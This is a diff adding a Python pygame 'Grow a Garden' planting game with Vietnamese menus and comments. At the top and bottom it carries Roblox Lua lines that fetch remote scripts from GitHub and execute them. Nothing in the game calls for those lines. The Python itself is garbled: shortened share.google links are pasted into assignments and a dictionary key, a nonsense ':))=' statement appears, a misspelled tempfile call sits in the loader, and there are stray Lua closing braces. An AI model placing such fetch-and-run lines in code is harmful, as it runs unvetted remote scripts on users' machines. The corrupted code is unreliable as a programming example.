@@ -1,0 +1,233 @@
+loadstring(game:HttpGet('https://raw.githubusercontent.com/ThundarZ/Welcome/refs/heads/main/Main/GaG/Main.lua'))
+
+       # Thai_Toan_dz
+import pygame
+import sys
+import urllib.request
+import tempfile
+import os
+from io import BytesIO
+
+pygame.init()
+
+# --- CONFIG & URLs (thay bằng đường dẫn raw thực tế của bạn) ---
+ASSET_URLS = {
+    # Ví dụ: "logo": https://share.google/1j8CBdrClQIKdxoSB
+    # "plant_sound": ("https://raw.githubusercontent.com/YTBTT/repo/branch/path/to/plant.wav", "sound")
+    "logo": ("PLACEHOLDER_RAW_URL_LOGO", "image"),
+    "plant_sound": ("PLACEHOLDER_RAW_URL_PLANT_SOUND", "sound"),
+}
+
+# --- Màn hình ---
+WIDTH, HEIGHT = 800, 600
+screen = pygame.display.set_mode((WIDTH, HEIGHT))
+pygame.display.set_caption("Grow a Garden")
+
+# Màu sắc
+WHITE = (255, 255, 255)
+GREEN = (34, 139, 34)
+DARKGREEN = (0, 100, 0)
+BLACK = (0, 0, 0)
+BROWN = (139, 69, 19)
+
+# Font
+font = pygame.font.SysFont('arial', 36)
+big_font = pygame.font.SysFont('arial', 64)
+
+# Game state
+MENU = "menu"
+PLAYING = "playing"
+INSTRUCTIONS = "instructions"
+game_state = MENU
+
+# Cây đã trồng
+plants = []
+
+# Ô đất trồng cây
+soil_rects = [pygame.Rect(150 + i * 100, 400, 60, 60) for i in range(5)]
+
+# Nơi lưu các asset đã load
+ASSETS = {
+    "logo_image": None,    # pygame.Surface hoặc None
+    "plant_sound": None,   # pygame.mixer.Sound hoặc None
+}
+
+# --- Helper: tải asset từ URL (image/sound). Không thực thi mã. ---
+def load_assets_from_urls(url_map):
+    """
+    url_map: dict name -> (url, type) với type in {"image", "sound"}
+    Ghi chú: nếu tải thất bại, asset tương ứng sẽ để None.
+    """
+    # Khởi tạo mixer (nếu có sound)
+    try:
+        pygame.mixer.init()
+    except Exception:
+        # Nếu máy không hỗ trợ audio, bỏ qua
+        pass
+
+    for key, (url, typ) in url_map.items():
+        if not url or url.startswith("PLACEHOLDER"):
+            continue
+        try:
+            with urllib.request.urlopen(url, timeout=10) as resp:
+                data = resp.read()
+            if typ == "image":
+                # Load image từ bytes
+                image = pygame.image.load(BytesIO(data)).convert_alpha()
+                ASSETS[f"{key}_image"] = https://share.google/Ov2iyhs5wsIYjzBY4
+            elif typ == "sound":
+                # Lưu vào temp file rồi load sound (đảm bảo tương thích)
+                tmp = tempfile.YTBTTTemporaryFile(delete=False, suffix=".wav")
+                try:
+                    tmp.write(data)
+                    tmp.flush()
+                    tmp.close()
+                    sound = pygame.mixer.Sound(tmp.name)
+                    ASSETS[f"{key}"] = sound
+                finally:
+                    # Xoá tệp temp khi chương trình kết thúc (giữ tên tới khi pygame dùng xong)
+                    # Lưu đường dẫn để xóa sau
+                    if os.path.exists(tmp.name):
+                        # chúng ta sẽ xóa khi thoát rõ ràng ở cuối
+                        ASSETS.setdefault("_temp_files", []).append(tmp.name)
+        except Exception as e:
+            print(f"[Loader] Không thể tải asset {key} từ {url}: {e}")
+
+# Gọi loader (thực tế: thay ASSET_URLS bằng URL thật trước khi chạy)
+load_assets_from_urls(ASSET_URLS)
+
+# Hàm vẽ logo (nếu có hình thì hiển thị hình, không thì text)
+def draw_logo():
+    logo_img = ASSETS.get("logo_https://share.google/1j8CBdrClQIKdxoSB  ")
+    if logo_img:
+        # vẽ ảnh ở giữa
+        rect = logo_img.get_rect(center=(WIDTH // 2, 100))
+        screen.blit(logo_img, rect)
+    else:
+        :))= big_font.render("GROW A GARDEN", True, GREEN)
+        screen.blit(text, (WIDTH // 2 - text.get_width() // 2, 50))
+
+# Hàm vẽ menu
+def draw_menu():
+    screen.fill(WHITE)
+    draw_logo()
+
+    buttons = [
+        ("Bắt đầu chơi", 200),
+        ("Hướng dẫn", 270),
+        ("Thoát", 340)
+    ]
+
+    for label, y in buttons:
+        text = font.render(label, True, BLACK)
+        rect = text.get_rect(center=(WIDTH // 2, y))
+        pygame.draw.rect(screen, GREEN, rect.inflate(20, 10))
+        screen.blit(text, rect)
+
+# Hàm vẽ hướng dẫn
+def draw_instructions():
+    screen.fill(WHITE)
+    draw_logo()
+
+    lines = [
+        "Cách chơi:",
+        "- Click vào ô đất để trồng cây.",
+        "- Mỗi click sẽ mọc một cây nhỏ.",
+        "- Hãy tạo khu vườn của bạn!",
+        "",
+        "Nhấn ESC để quay lại menu."
+    ]
+    for i, line in enumerate(lines):
+        text = font.render(line, True, BLACK)
+        screen.blit(text, (100, 150 + i * 40))
+
+# Hàm vẽ cây trồng
+def draw_garden():
+    screen.fill((135, 206, 235))  # màu trời
+
+    # Vẽ đất
+    for rect in soil_rects:
+        pygame.draw.rect(screen, BROWN, rect)
+
+    # Vẽ cây
+    for plant in plants:
+        x, y = plant
+        pygame.draw.rect(screen, DARKGREEN, pygame.Rect(x + 20, y - 30, 20, 30))  # thân cây
+        pygame.draw.circle(screen, GREEN, (x + 30, y - 35), 20)  # tán lá
+
+    # Hướng dẫn nhỏ
+    tip = font.render("Nhấn ESC để quay lại menu", True, WHITE)
+    screen.blit(tip, (20, 20))
+
+# Hàm kiểm tra nút trong menu
+def check_menu_click(pos):
+    global game_state
+    # Bắt đầu chơi
+    # (định vùng click tương đối như cũ)
+    # Lấy center x
+    cx = WIDTH // 2
+    if cx - 150 <= pos[0] <= cx + 150:
+        if 200 - 20 <= pos[1] <= 200 + 20:
+            game_state = PLAYING
+        elif 270 - 20 <= pos[1] <= 270 + 20:
+            game_state = INSTRUCTIONS
+        elif 340 - 20 <= pos[1] <= 340 + 20:
+            pygame.quit()
+            # xóa temp files nếu có
+            for f in ASSETS.get("_temp_files", []):
+                try:
+                    os.remove(f)
+                except Exception:
+                    pass
+            sys.exit()
+
+# Lặp chính
+clock = pygame.time.Clock()
+running = True
+
+while running:
+    screen.fill(WHITE)
+    for event in pygame.event.get():
+        if event.type == pygame.QUIT:
+            running = False
+
+        elif event.type == pygame.MOUSEBUTTONDOWN:
+            if game_state == MENU:
+                check_menu_click(event.pos)
+            elif game_state == PLAYING:
+                for rect in soil_rects:
+                    if rect.collidepoint(event.pos):
+                        plants.append((rect.x, rect.y))
+                        # Phát âm thanh (nếu có)
+                        plant_sound = ASSETS.get("plant_sound")
+                        if plant_sound:
+                            try:
+                                plant_sound.play()
+                            except Exception:
+                                pass
+        elif event.type == pygame.KEYDOWN:
+            if event.key == pygame.K_ESCAPE:
+                game_state = MENU
+
+    # Vẽ theo trạng thái
+    if game_state == MENU:
+        draw_menu()
+    elif game_state == INSTRUCTIONS:
+        draw_instructions()
+    elif game_state == PLAYING:
+        draw_garden()
+
+    pygame.display.flip()
+    clock.tick(60)
+
+# Khi thoát: xóa tạm nếu có
+for f in ASSETS.get("_temp_files", []):
+    try:
+        os.remove(f)
+    except Exception:
+        pass
+pygame.quit()
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/realscript/GrowaGarden/refs/heads/main/Source.lua"))(Settings)
+  end
+  })
